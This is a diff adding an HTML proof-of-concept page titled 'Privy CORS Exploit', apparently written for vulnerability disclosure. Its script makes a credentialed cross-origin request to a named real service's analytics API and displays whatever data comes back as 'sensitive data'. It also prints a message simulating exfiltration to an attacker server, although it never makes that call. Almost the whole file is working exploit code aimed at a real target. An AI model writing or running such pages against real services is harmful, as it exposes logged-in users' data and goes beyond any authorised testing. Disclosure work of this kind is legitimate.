@@ -1,0 +1,49 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Privy CORS PoC</title>
+</head>
+<body>
+    <h2>Privy CORS Exploit Proof of Concept</h2>
+    <div id="output"></div>
+
+    <script>
+        const output = document.getElementById('output');
+        const targetUrl = 'https://dashboard.privy.io/api/v1/analytics_events';
+        
+        output.innerHTML += '<p>Attempting to fetch: ' + targetUrl + '</p>';
+        
+        fetch(targetUrl, {
+            method: 'GET',
+            credentials: 'include',
+            headers: {
+                'Content-Type': 'application/json',
+            }
+        })
+        .then(response => {
+            output.innerHTML += '<p>Response Status: ' + response.status + '</p>';
+            const corsHeader = response.headers.get('Access-Control-Allow-Origin');
+            const credsHeader = response.headers.get('Access-Control-Allow-Credentials');
+            
+            output.innerHTML += '<p>CORS Headers Found:</p>';
+            output.innerHTML += '<ul>';
+            output.innerHTML += '<li>Access-Control-Allow-Origin: ' + corsHeader + '</li>';
+            output.innerHTML += '<li>Access-Control-Allow-Credentials: ' + credsHeader + '</li>';
+            output.innerHTML += '</ul>';
+            
+            if (!response.ok) {
+                throw new Error('HTTP error! status: ' + response.status);
+            }
+            return response.json();
+        })
+        .then(data => {
+            output.innerHTML += '<p style="color: green;">SUCCESS! Retrieved sensitive data:</p>';
+            output.innerHTML += '<pre>' + JSON.stringify(data, null, 2) + '</pre>';
+            output.innerHTML += '<p>Simulating data exfiltration to attacker server...</p>';
+        })
+        .catch(error => {
+            output.innerHTML += '<p style="color: red;">Request failed: ' + error.message + '</p>';
+        });
+    </script>
+</body>
+</html>
